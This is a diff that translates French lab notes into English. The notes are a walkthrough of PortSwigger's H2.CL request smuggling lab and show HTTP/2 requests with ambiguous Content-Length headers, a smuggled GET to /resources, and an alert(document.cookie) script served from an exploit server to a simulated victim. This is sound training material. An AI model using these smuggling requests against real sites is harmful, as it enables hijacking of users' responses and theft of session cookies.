@@ -1,26 +1,45 @@
 ---
-icon: right-left
+description: >-
+  H2.CL Request Smuggling notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
+icon: arrow-right-arrow-left
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# H2.CL Request Smuggling
 
-# Smuggling H2.CL
-
-### H2.CL request smuggling
+### H2.CL Request Smuggling
 
 {% embed url="https://portswigger.net/web-security/request-smuggling/advanced/lab-request-smuggling-h2-cl-request-smuggling" %}
 
-Ce laboratoire est vulnérable au **request smuggling** car le serveur front-end rétrograde les requêtes **HTTP/2** même lorsqu’elles comportent une longueur ambiguë.
+This lab is vulnerable to **request smuggling** because the front-end server downgrades **HTTP/2** requests even when they have an ambiguous length.
 
-L’objectif est de mener une attaque permettant au navigateur de la victime de charger et exécuter un **fichier JavaScript malveillant** hébergé sur l’exploit server, contenant :
+The objective is to conduct an attack allowing the victim's browser to load and execute a **malware JavaScript file** hosted on the exploit server, containing:
 
 ```javascript
 alert(document.cookie)
 ```
 
-L’utilisateur victime visite la page d’accueil toutes les **10 secondes**.
+The victim user visits the homepage every **10 seconds**.
 
-#### **Déclenchement d’un 404 via smuggling**
+#### **Switching a 404 via Smuggling**
 
-On force une incohérence de longueur afin de provoquer un **404 Not Found** :
+A length incoherence is required to cause a **404 Not Found**:
 
 ```http
 POST / HTTP/2
@@ -35,15 +54,15 @@ Content-Length: 11
 test=test
 ```
 
-#### **Analyse du comportement de l’application**
+#### **Analysis of Application Behaviour**
 
-La page charge automatiquement un script :
+The page automatically loads a script:
 
 `resources/js/analytics.js?uid=3309545055`
 
 <figure><img src="../../.gitbook/assets/{F62B3C60-F05D-4E6D-87F7-F140517019A5}.png" alt=""><figcaption></figcaption></figure>
 
-Ce script génère un identifiant aléatoire et envoie une requête vers :
+This script generates a random identifier and sends a query to:
 
 ```javascript
 /analytics?id=<valeur aléatoire>
@@ -51,7 +70,7 @@ Ce script génère un identifiant aléatoire et envoie une requête vers :
 
 <figure><img src="../../.gitbook/assets/{D9860077-F17F-43EA-A3C6-9F38AC3C193D}.png" alt=""><figcaption></figcaption></figure>
 
-Extrait de la fonction :
+Extract from function:
 
 ```javascript
 function randomString(length, chars) {
@@ -63,9 +82,9 @@ var id = randomString(16, '0123456789abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQ
 fetch('/analytics?id=' + id)
 ```
 
-#### **Observation des chemins acceptés**
+#### **Observation of Accepted Paths**
 
-Une requête smuggled vers :
+A smuggled query to:
 
 ```http
 GET /resources HTTP/1.1
@@ -77,18 +96,18 @@ test=test
 
 <figure><img src="../../.gitbook/assets/{E415EF65-91A1-46D2-8CA6-45BAD213BACA}.png" alt=""><figcaption></figcaption></figure>
 
-est acceptée.
+is accepted.
 
-En revanche, d’autres chemins ne le sont pas.
+On the other hand, other paths are not.
 
 <figure><img src="../../.gitbook/assets/{BE9B35B3-50E4-40C7-B98B-9AB38093AD5E}.png" alt=""><figcaption></figcaption></figure>
 
-#### **Injection du script malveillant**
+#### **Injection Du Script Malveillant**
 
-On place notre charge utile dans le fichier fourni par l’exploit server :
+We place our payload in the file provided by the exploit server:
 
-* nom du fichier : **resources**
-* contenu (body) :
+* file name: **resources**
+* body content:
 
 ```javascript
 <script>alert(document.cookie)</script>
@@ -96,6 +115,6 @@ On place notre charge utile dans le fichier fourni par l’exploit server :
 
 <figure><img src="../../.gitbook/assets/{D8286DCB-E2EE-4DD9-B016-FA707D66A69D}.png" alt=""><figcaption></figcaption></figure>
 
-La victime est redirigée vers ce fichier, et le navigateur exécute l’alerte, confirmant l’exploitation.
+The victim is redirected to this file, and the browser executes the alert, confirming the exploitation.
 
 <figure><img src="../../.gitbook/assets/{BF87F632-9D21-4148-8EF4-51A8CF572AE1}.png" alt=""><figcaption></figcaption></figure>
